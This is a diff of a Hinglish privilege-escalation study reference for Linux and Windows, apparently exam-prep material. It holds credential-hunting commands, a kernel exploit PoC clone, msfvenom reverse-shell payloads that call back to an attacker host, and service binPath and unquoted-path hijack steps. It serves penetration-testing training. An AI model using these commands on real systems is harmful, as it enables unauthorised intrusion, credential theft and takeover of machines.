+</code></pre></details><hr/><span id="ref-c4-i-have-a-linux-shell-what-now"></span><h2 id="ref-12-privilege-escalation-linux-every-vector">12. PRIVILEGE ESCALATION --- LINUX (HAR VECTOR)</h2><div class="privescUnifiedIndex"><!-- #847: index mirrors privesc-unified.js MAP; update together. --><p><b>Privilege Escalation — Ek Hi Jagah: unified index.</b> Unified desk me Linux (12.x) aur Windows (13.x) dono me wahi 12 steps, usi order me hain. Pehle apna step chuno, phir apna OS. Neeche wale detailed sections usi vector order me hain. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) aur Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) unified desk ke har step ke andar linked hain.</p><table><tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr><tr><td>1. Baseline (shuruaati jaankari)</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — yahan se shuru karo →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Windows post-shell workflow →</button></td></tr><tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.1 Fast filesystem triage →</button></td></tr><tr><td>3. Automated pass — SAVE KARO + PADHO</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.2 Automated tools — ye pehle chalao →</button></td></tr><tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.8 DPAPI / credential stores →</button></td></tr><tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.6 Token / Potato decision tree →</button></td></tr><tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.3 Services — ACL + binary + registry + path →</button></td></tr><tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">12.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">13.4 Scheduled tasks &amp; autoruns →</button></td></tr><tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.13 Named pipes / IPC →</button></td></tr><tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.11 Registry / ACL / file permissions →</button></td></tr><tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Installed / custom applications →</button></td></tr><tr><td>11. Context badle to dobara enumeration</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.15 Windows privesc decision tree →</button></td></tr><tr><td>12. Kernel / driver / CVE SABSE AAKHIR ME</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.14 Kernel / driver CVE triage →</button></td></tr></table></div><details id="ref-12-1-copy-fail-cve-2026-31431"><summary>⚠ 12.1 Copy Fail --- CVE-2026-31431</summary><ul><li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li><li>Alternate Python PoC: <a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li></ul><p>Linux kernel local privilege escalation research/PoCs. Exact kernel/distro build aur prerequisites verify karo.</p><p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Affected (PoC repos ke hisab se): 4.14 se kernels; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — use se pehle target distro ke liye exact fixed kernel NVD se confirm karo. Pehle check karo: <code>uname -r; lsmod | grep algif_aead</code> (ye <code>AF_ALG</code>/<code>algif_aead</code> path ek prerequisite hai). <code>danielino</code> fork Theori PoC ke muqable unverified hai — use unverified hi maano.</p><pre class="ref-code"><code class="language-bash"># Is file me koi verified runnable invocation record nahi hai — sirf version
 # match par yahan se shuru mat karo. Agar upar wala gate pass ho, to Theori repo se kaam karo:
 git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
 cd copy-fail-CVE-2026-31431
@@ -13958,7 +13958,67 @@ Kya public reproducer target se match karta hai?
 2. Main exact kaun sa input/file/path control karta hun?
 3. Privileged process ko mera input consume karne par kya majboor karta hai?
 4. Kaunsa minimal test host tode bina control prove karta hai?
-</code></pre><p>Agar tum <strong>1–3</strong>ka jawab nahi de sakte, to exploit karne ke bajaye enumeration jaari rakho.</p></details><hr/><details id="ref-13-1-automated-tools-run-these-first"><summary>⚙ 13.1 Automated Tools --- Ye Pehle Chalao</summary><pre class="ref-code"><code class="language-powershell"># ARCH CHECK PEHLE — koi binary chalane se pehle (32-bit target ko galat
+</code></pre><p>Agar tum <strong>1–3</strong>ka jawab nahi de sakte, to exploit karne ke bajaye enumeration jaari rakho.</p></details><hr/><span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span><h2 id="ref-13-privilege-escalation-windows-every-vector">13. PRIVILEGE ESCALATION --- WINDOWS (EVERY VECTOR)</h2><p><b>Windows privilege escalation — har vector, order me.</b> 13.1 se shuru karo, ek-ek vector neeche dekho, aur woh branch park kar do jisme privileged context, controllable object, ya trigger missing ho. Kernel aur driver CVEs sabse aakhir me hain, 13.14 par.</p><details id="ref-13-0-v16-windows-post-shell-workflow"><summary>➜ 13.1 Windows PrivEsc Situational Awareness --- HAMESHA YAHIN SE SHURU KARO</summary><p><b>Check karo:</b> identity, privileges, groups, build, patch level, network aur listeners. <b>Padho:</b> tum kaun ho, yahi decide karta hai kaun se vectors hain. <b>Signal:</b> privileged group, sensitive privilege, ya non-default application. Kuch exploit karne se pehle validate karo.</p><p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p><blockquote><p><strong>CORE:</strong> Is workflow ka maksad do aam galtiyon ko rokna hai: automated enumeration bina padhe chalana, aur aasan privilege, credential, service aur task paths check kiye bina kernel/CVE exploitation par koodna.</p></blockquote><pre class="ref-code"><code class="language-text">WINDOWS SHELL
+  ↓
+BASELINE identity / privileges / OS / network
+  ↓
+QUICK FILESYSTEM TRIAGE (C:\, Users, Program Files, ProgramData)
+  ↓
+PRIVESCHECK / WINPEAS / SEATBELT → OUTPUT SAVE KARO → USE PADHO
+  ↓
+CREDENTIALS / HISTORY / CONFIG / SAVED CREDS
+  ↓
+TOKEN PRIVILEGES
+  ↓
+SERVICES → TASKS → AUTORUNS / INSTALLER POLICY
+  ↓
+LOCAL-ONLY LISTENERS + NON-DEFAULT SOFTWARE / CUSTOM BINARIES
+  ↓
+EXACT HYPOTHESIS: privileged actor + controlled object + trigger
+  ↓
+VALIDATE → EXPLOIT
+  ↓
+NAYI IDENTITY? YE LOOP DOBARA SHURU KARO
+  ↓
+DRIVER / KERNEL / PATCH CVE AAKHIR ME
+</code></pre><h3>Baseline (shuruaati jaankari)</h3><pre class="ref-code"><code class="language-cmd">whoami /all
+hostname
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+ipconfig /all
+route print
+netstat -ano
+net user %USERNAME%
+net localgroup administrators
+</code></pre><span id="ref-13-0-filesystem-triage"></span><h3>Fast filesystem triage</h3><pre class="ref-code"><code class="language-cmd">dir C:\ /a
+tree /F /A C:\Users
+dir "C:\Program Files"
+dir "C:\Program Files (x86)" 2&gt;nul
+dir C:\ProgramData /a
+</code></pre><p>Non-default folders, doosre readable user profiles, application data, custom services, web roots, backup/config files aur har woh cheez dekho jo kisi installed process/listener ko samjhaye.</p><h3>Automated pass — output evidence hai, sajawat nahi</h3><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
+# PowerUp (PowerSploit) — legacy supplementary checks
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PowerUp.ps1; Invoke-AllChecks }" | Tee-Object powerup.txt
+# Matching WinPEAS build use karo: 64-bit par winpeasx64.exe, 32-bit par
+# winpeasx86.exe — pehle [System.Environment]::Is64BitOperatingSystem check karo.
+.\winpeasx64.exe -a -e | Tee-Object winpeas.txt
+.\Seatbelt.exe -group=all &gt; seatbelt.txt
+</code></pre><p>Saved output is order me padho: credentials → privileges → services → tasks → registry/installer/autoruns → installed applications/internal listeners → patch/kernel suggestions.</p><p><strong>PowerUp note:</strong> PowerUp PowerSploit collection ka hissa hai. Uske output ko leads maano, proof nahi; privilege escalation try karne se pehle service permissions, writable paths, registry settings aur trigger conditions manually verify karo.</p><h3>Credential pass</h3><pre class="ref-code"><code class="language-cmd">cmdkey /list
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2&gt;nul
+dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
+dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
+</code></pre><p>Program Files/ProgramData/AppData ke neeche service/application configuration aur readable profiles bhi inspect karo. Naya recovered credential turant Credential Debt/fan-out workflow me jaana chahiye.</p><h3>Services aur tasks</h3><pre class="ref-code"><code class="language-powershell">Get-CimInstance Win32_Service | Select-Object Name,StartName,State,StartMode,PathName
+schtasks /query /fo LIST /v
+Get-ScheduledTask | Select-Object TaskName,TaskPath,State
+</code></pre><p>Har candidate ke liye verify karo: privileged account → writable binary/config/directory/ACL → start/restart/trigger karne ki ability (ya ek predictable natural trigger).</p><h3>Sirf local par sunne wale listeners aur software</h3><pre class="ref-code"><code class="language-powershell">Get-NetTCPConnection -State Listen | Sort-Object LocalPort | Format-Table LocalAddress,LocalPort,OwningProcess
+Get-Process | Select-Object Id,ProcessName,Path
+Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
+Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
+</code></pre><p>Agar service sirf loopback par sunti hai, to use target se hi test karo aur PID ko application/config se correlate karo. High-value service ko sirf isliye ignore mat karo ki Kali us tak direct nahi pahunch sakta.</p><h3>Dobara enumeration ka trigger</h3><pre class="ref-code"><code class="language-text">NAYA USER / NAYA GROUP / ADMIN / SYSTEM / NAYA CREDENTIAL / NAYA ROUTE
+  → whoami /all again
+  → credential visibility checks repeat karo
+  → listeners/services/tasks dobara check karo
+  → agar domain joined hai, to nayi identity se AD dobara enumerate karo
+</code></pre><h3>Kernel / driver / missing patch</h3><p>Higher-signal configuration paths ke baad aakhri sahara. Testing se pehle exact build, architecture, patch level, driver/component, exploit prerequisites aur crash/recovery plan confirm karo.</p></details><details id="ref-13-1-automated-tools-run-these-first"><summary>⚙ 13.2 Automated Enumeration --- Chalao, Phir Manually Validate Karo</summary><p><b>Check karo:</b> WinPEAS, PrivescCheck, Seatbelt, SharpUp aur Watson, output files me save karke. <b>Padho:</b> pehle credentials, phir privileges, services, tasks aur registry. <b>Signal:</b> woh finding jo tum manually prove kar sako — sirf red line lead hai, proof nahi.</p><pre class="ref-code"><code class="language-powershell"># ARCH CHECK PEHLE — koi binary chalane se pehle (32-bit target ko galat
 # binary milegi agar tum pehle winpeasx64.exe chalao aur ye note baad me padho):
 [System.Environment]::Is64BitOperatingSystem   # True = 64-bit, winpeasx64.exe use karo; False = 32-bit, winpeasx86.exe use karo
 cd C:\Users\Public  # pehle writable dir — reverse shell aksar System32 me start hota hai, jahan PrivescCheck report write chup-chaap fail ho jata hai
@@ -13988,23 +14048,122 @@ net user
 net localgroup administrators
 </code></pre><p>Architecture is block ke top par pehle hi check ho chuki hai — <code>winpeasx64.exe</code> 64-bit par, <code>winpeasx86.exe</code> 32-bit par. Non-interactive reverse shell me jo output redirect nahi hota, woh scroll hokar nikal jata hai aur dobara nahi padha ja sakta — upar wala har tool apna output save karta hai ( <code>&gt; *.txt</code> / <code>Tee-Object</code> redirections dekho).</p><pre class="ref-code"><code class="language-text">AccessChk
 Process Explorer (sirf GUI — interactive session chahiye)
-Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.9/13.21)
+Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.10)
 LOLBAS
 SharpDPAPI
-</code></pre></details><details id="ref-13-2-services-acl-binary-registry-path"><summary>🛠️ 13.2 Services --- ACL + Binary + Registry + Path</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ PEHLI PASAND · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:SERVICE]</code></p><pre class="ref-code"><code class="language-powershell"># Bina filter ke ye HAR service dump karta hai — do known-low accounts exclude karo
+</code></pre><span id="ref-13-16-automated-tools-run-these-first-2"></span><h3>Automated Tools --- Manual Checks</h3><p><b>Manual checks jo automated pass ke saath hain</b> (exact build/architecture, hotfixes, searchsploit triage). Watson notes is section me upar hain; local-file PowerUp form 13.1 me hai.</p><pre class="ref-code"><code class="language-powershell"># ── QUICK MANUAL CHECK (YAHAN SE SHURU KARO) ──
+whoami /priv
+whoami /groups
+net user $env:USERNAME
+net localgroup administrators
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
+# Exact version/build/architecture (PowerShell):
+Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber,OSArchitecture
+[System.Environment]::OSVersion.Version
+Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn
+# Har jagah -First 20 (13.14 / Tree L): ek sample size ek
+# wajah ke saath — recent patch First-10 cut se miss ho sakta hai.
+# Purane Windows fallback: upar wala Get-HotFix use karo — WMIC naye Windows par
+# deprecated ya absent hai, wmic qfe use mat karo.
+
+# ── OS VERSION / BUILD → KNOWN EXPLOIT CHECK ──
+# Exact OS edition, version, build, architecture aur installed hotfixes use karo.
+# Isi build se match karte public CVEs ya PoCs dhoondho (sirf "Windows" nahi).
+# Local Exploit-DB lookup, agar searchsploit available hai:
+searchsploit "CVE-2021-1675"  # CVE ya MS number se, marketing version se nahi — Exploit-DB titles CVE se keyed hain
+# Worked example — 10 1909 ko systeminfo se is host ke exact version ya build se
+# badlo. Literal <version/build> placeholder paste nahi ho sakta.
+# Findings cross-check karo: https://www.exploit-db.com/
+# CVE ya vendor advisories: https://msrc.microsoft.com/update-guide
+# Affected ya fixed builds, required privileges, configuration aur patch
+# status verify karo. Akela version match prove NAHI karta ki host exploitable hai.
+# PoC tab tak mat chalao jab tak uske prerequisites aur impact samajh na aaye.
+
+# ── WINPEAS / POWERUP / SEATBELT / SHARPUP / WATSON ──
+# Automated pass is section me upar hai — use yahan dobara mat chalao.
+# WinPEAS: matching build use karo, winpeasx64.exe (64-bit) ya
+# winpeasx86.exe (32-bit); [System.Environment]::Is64BitOperatingSystem check karo.
+# PowerUp: sirf local-file dot-source — 13.1 dekho:
+#   &amp; { . .\PowerUp.ps1; Invoke-AllChecks }
+# PowerUp ko plain HTTP par IEX-download mat karo. Sherlock deprecated hai —
+# iske badle Watson / PrivescCheck use karo.
+</code></pre></details><details id="ref-13-2-services-acl-binary-registry-path"><summary>🛠️ 13.3 Services --- ACL, Binary, Unquoted Path &amp; Registry</summary><p><b>Check karo:</b> service account, binary path, quoting, binary aur directory ACLs, service ACL aur registry values. <b>Padho:</b> privileged context plus controllable object plus trigger. <b>Signal:</b> teeno ek saath — sirf unquoted path kuch prove nahi karta.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ PEHLI PASAND · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:SERVICE]</code></p><pre class="ref-code"><code class="language-powershell"># Bina filter ke ye HAR service dump karta hai — do known-low accounts exclude karo
 # (LocalService/NetworkService) aur baaki inspect karo; named service ya admin
 # accounts (svc_backup, DOMAIN\svc) wahi hain jo aksar flaw ke owner hote hain:
 Get-CimInstance Win32_Service | Where-Object {$_.StartName -notmatch 'LocalService|NetworkService'} |
   Select Name,StartMode,State,StartName,PathName
 Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} |
   Select Name,PathName,StartName
-# Permissions yahan AccessChk se validate karo (sirf 13.17 me nahi):
+# Permissions yahan AccessChk se validate karo (sirf 13.3 me nahi):
 .\accesschk.exe /accepteula -uwcqv "Authenticated Users" &lt;SERVICE&gt; &gt; accesschk-svc.txt
 .\accesschk.exe /accepteula -uwcqv "Authenticated Users" * &gt; accesschk-all.txt
 
 sc.exe query
 sc.exe qc &lt;SERVICE&gt;
-</code></pre><p>Check karo:</p><ul><li>[ ] Unquoted service path</li><li>[ ] Writable executable</li><li>[ ] Writable parent directory</li><li>[ ] Weak service ACL</li><li>[ ] Weak registry ACL</li><li>[ ] Change-config/start permissions</li><li>[ ] SYSTEM service account</li><li>[ ] DLL/module dependencies</li></ul><p>Sirf WinPEAS par bharosa karne ke bajaye permissions validate karne ke liye AccessChk use karo.</p></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.3 Scheduled Tasks &amp; Autoruns</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ jab SYSTEM/high-privileged target writable ho · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Bina filter ke schtasks HAR task verbosely dump karta hai — SYSTEM tasks ke liye filter karo:
+</code></pre><p>Check karo:</p><ul><li>[ ] Unquoted service path</li><li>[ ] Writable executable</li><li>[ ] Writable parent directory</li><li>[ ] Weak service ACL</li><li>[ ] Weak registry ACL</li><li>[ ] Change-config/start permissions</li><li>[ ] SYSTEM service account</li><li>[ ] DLL/module dependencies</li></ul><p>Sirf WinPEAS par bharosa karne ke bajaye permissions validate karne ke liye AccessChk use karo.</p><span id="ref-13-17-service-exploits"></span><h3>Service Exploits</h3><pre class="ref-code"><code class="language-cmd">REM ── PRE-FLIGHT ────────────────────────────────────────────────
+REM Pehle Kali par set karo (asli values, placeholders nahi):
+REM   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
+REM   export LPORT=4444
+REM phir: echo $LHOST $LPORT — neeche har $LHOST/$LPORT yahi values use karta hai.
+REM ── UNQUOTED SERVICE PATH ────────────────────────────────────
+REM PowerShell (Get-CimInstance use karo, WMIC/Get-WmiObject nahi):
+Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} | Select Name,PathName,StartMode
+
+REM Udaaharan: C:\Program Files\Vulnerable App\service.exe
+REM Pehle HAR path segment par icacls check karo — low-priv user aam taur par
+REM C:\ root nahi likh sakta; payload PEHLE writable segment par rakho:
+REM   icacls C:\ &amp;&amp; icacls "C:\Program Files" &amp;&amp; icacls "C:\Program Files\Vulnerable App"
+REM Payload yahan rakhne ki koshish karo: C:\Program Files\Vulnerable.exe
+REM msfvenom KALI par chalta hai — ye Windows path par nahi likh sakta. Kali
+REM path par generate karo, file target par transfer karo (§15.2), phir rakho:
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/Program.exe
+REM   (target, transfer ke baad) copy /y C:\Users\Public\Program.exe "C:\Program Files\Vulnerable.exe"
+sc start VulnService
+
+REM ── WEAK SERVICE PERMISSIONS ──────────────────────────────────
+.\accesschk.exe /accepteula -uwcqv Users VulnService &gt; accesschk.txt  # Users domain host par Authenticated Users ka superset hai — ek scan kaafi hai
+REM Bare `*` ne bina output file ke SAARE services scan kiye — search nahi ho sakta. Scope
+REM test ho rahi service tak rakho aur output save karo (accesschk.txt).
+REM Agar SERVICE_ALL_ACCESS ya SERVICE_CHANGE_CONFIG hai:
+REM PEHLE BACKUP — current config record karo aur original binary copy karo:
+sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
+for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
+copy /y "%ORIGBIN%" C:\Windows\Temp\svc-orig.exe
+sc config VulnService binPath= "C:\Users\Public\shell.exe"
+sc stop VulnService &amp;&amp; sc start VulnService
+REM Kaam ho jaye (ya service toot jaye) to RESTORE karo — LIVE commands hain, comments nahi:
+REM (is block ko paste karne se asal me restore hona chahiye; purana REM-commented version kabhi chala hi nahi)
+for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
+sc config VulnService binPath= "%ORIGBIN%"
+copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%"
+sc stop VulnService &amp;&amp; sc start VulnService
+
+REM ── WRITABLE SERVICE BINARY ────────────────────────────────────
+REM Pehle sc qc se ASLI service path nikalo — C:\path\to\service.exe ek
+REM placeholder hai jo paste nahi ho sakta:
+sc qc VulnService
+icacls "&lt;PathName-from-sc-qc&gt;"
+REM Agar (W) write access hai — PEHLE BACKUP, upar jaisa hi:
+REM sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
+REM copy /y "&lt;PathName-from-sc-qc&gt;" C:\Windows\Temp\svc-orig.exe
+REM Pehle shell.exe banao — is block me woh abhi hai hi nahi (msfvenom
+REM line upar unquoted-path block me hai; use yahan Kali par dohrao):
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/shell.exe
+REM   (target, transfer ke baad) copy /y C:\Users\Public\shell.exe "&lt;PathName-from-sc-qc&gt;"
+sc stop VulnService &amp;&amp; sc start VulnService
+REM RESTORE: copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%" (upar svc-backup.txt se parse kiya) phir restart karo.
+</code></pre><h3><code>sc qc</code> output kaise padhein</h3><pre class="ref-code"><code class="language-text">[SC] QueryServiceConfig SUCCESS
+
+SERVICE_NAME: VulnSvc
+        TYPE               : 10  WIN32_OWN_PROCESS
+        START_TYPE         : 2   AUTO_START
+        ERROR_CONTROL      : 1   NORMAL
+        BINARY_PATH_NAME   : C:\Program Files\Vuln App\service.exe --config C:\ProgramData\vuln.ini
+        LOAD_ORDER_GROUP   :
+        TAG                : 0
+        DISPLAY_NAME       : Vuln Service
+        DEPENDENCIES       : RpcSs
+        SERVICE_START_NAME : LocalSystem</code></pre><p><strong>Chaaro fields jo path decide karte hain:</strong></p><ul><li><code>BINARY_PATH_NAME</code> — asal me kya chalta hai. Pehle arguments hatao (<code>--config ...</code> path ka hissa nahi hai), phir check karo: path quoted hai kya? Spaces wala unquoted path (<code>C:\Program Files\Vuln App\service.exe</code>) Windows ko pehle <code>C:\Program.exe</code>, phir <code>C:\Program Files\Vuln.exe</code> try karwata hai, asal binary se pehle — writable earlier segment hi privesc path hai. Quoted hai, ya spaces nahi hain, to ye trick dead hai; uske badle binary aur directory ACLs <code>icacls</code> se check karo (13.11).</li><li><code>SERVICE_START_NAME</code> — kis ke roop me chalta hai. <code>LocalSystem</code> matlab SYSTEM, yahi prize hai. Named service account (<code>DOMAIN\svc_backup</code>) us identity tak lateral move hai. Low-privilege user account privesc ke liye aam taur par dead end hai.</li><li><code>START_TYPE</code> — kab chalta hai, yahi tumhara trigger hai. <code>AUTO_START</code> boot par chalta hai, to reboot use trigger karega. <code>DEMAND_START</code> sirf start karne par chalta hai, to start permission ya natural trigger chahiye. <code>DISABLED</code> chalega hi nahi — park kar do.</li><li><code>DEPENDENCIES</code> — woh services jo pehle start honi chahiye; sirf tab kaam ki jab dependency hi chain ki writable ya stoppable kadi ho.</li></ul><p><strong>Signal reading:</strong> <code>SERVICE_START_NAME : LocalSystem</code> plus binary ya directory jo tum likh sakte ho, ya unquoted path jiska earlier segment writable ho, ye privesc path hai. Low-privilege account se chalta hai to zyada se zyada lateral movement hai, ACLs kuch bhi kahen. Kuch replace karne se pehle binary aur uski directory par <code>icacls</code> se ACLs validate karo (13.11), aur original ka backup lo.</p></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.4 Scheduled Tasks &amp; Autoruns</summary><p><b>Check karo:</b> SYSTEM ya kisi privileged account se chalne wale tasks aur autoruns. <b>Padho:</b> executable, script, arguments aur working directory. <b>Signal:</b> privileged trigger jo aisi cheez ki taraf ishara kare jise tum likh sakte ho.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ jab SYSTEM/high-privileged target writable ho · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Bina filter ke schtasks HAR task verbosely dump karta hai — SYSTEM tasks ke liye filter karo:
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -notlike "*$env:USERNAME"} |  # woh tasks jo tumhare roop me NAHI chal rahe — service accounts samet
   Select-Object TaskName,TaskPath,State,@{n='RunAs';e={$_.Principal.UserId}}
 schtasks /query /fo LIST /v
@@ -14015,10 +14174,60 @@ reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Shell
-</code></pre><p>Check karo:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable hai</li></ul></details><details id="ref-13-4-token-impersonation-potato-decision-tree"><summary>POTATO 13.4 Token Impersonation / Potato Decision Tree</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ jab prerequisites match karein · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><p><code>[WIN:SEIMPERSONATE]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
+</code></pre><p>Check karo:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable hai</li></ul><h3><code>schtasks /query /fo LIST /v</code> output kaise padhein</h3><pre class="ref-code"><code class="language-text">TaskName:                             \VulnTask
+Next Run Time:                        12/13/2026 9:00:00 AM
+Status:                               Ready
+Logon Mode:                           Interactive/Background
+Last Run Time:                        12/12/2026 9:00:00 AM
+Last Result:                          0
+Author:                               ACCESS\Administrator
+Task To Run:                          C:\Program Files\Vuln App\task.exe --check
+Start In:                             C:\Program Files\Vuln App
+Comment:                              N/A
+Scheduled Task State:                 Enabled
+Idle Time:                            Disabled
+Power Management:                     Stop On Battery Mode, No Start On Batteries
+Run As User:                          SYSTEM
+Delete Task If Not Rescheduled:       Disabled
+Stop Task If Runs X Hours and X Mins: 72:00:00
+Schedule:                             Scheduling data is not available in this format.
+Schedule Type:                        Daily
+Start Time:                           9:00:00 AM
+Start Date:                           12/1/2026
+End Date:                             N/A
